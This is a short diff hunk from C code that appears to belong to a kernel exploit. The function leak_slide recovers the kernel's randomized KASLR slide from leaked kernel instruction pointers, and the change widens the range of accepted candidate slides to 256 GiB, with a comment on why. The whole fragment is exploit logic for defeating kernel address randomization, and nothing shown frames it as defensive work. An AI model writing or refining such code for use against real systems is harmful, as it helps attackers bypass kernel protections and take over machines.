@@ -212,7 +212,9 @@ static int leak_slide(uint64_t *g_text)
         if ((ip >> 40) != 0xffffffULL) continue;
         for (h = 0; h < MUNCH_NHOT; h++) {
             uint64_t c = (ip - MUNCH_KIMAGE_TEXT_BASE - munch_hot[h]) & ~0x1fffffULL;
-            if (c > 0x40000000ULL) continue;
+            /* c is the randomized slide itself (tens of GiB), not an offset
+             * inside the 58 MiB image. Keep a generous 256 GiB VA39 bound. */
+            if (c >= 0x4000000000ULL) continue;
             for (k = 0; k < nc; k++) if (cand[k] == c) break;
             if (k == nc) { if (nc >= 512) continue; cand[nc++] = c; }
         }
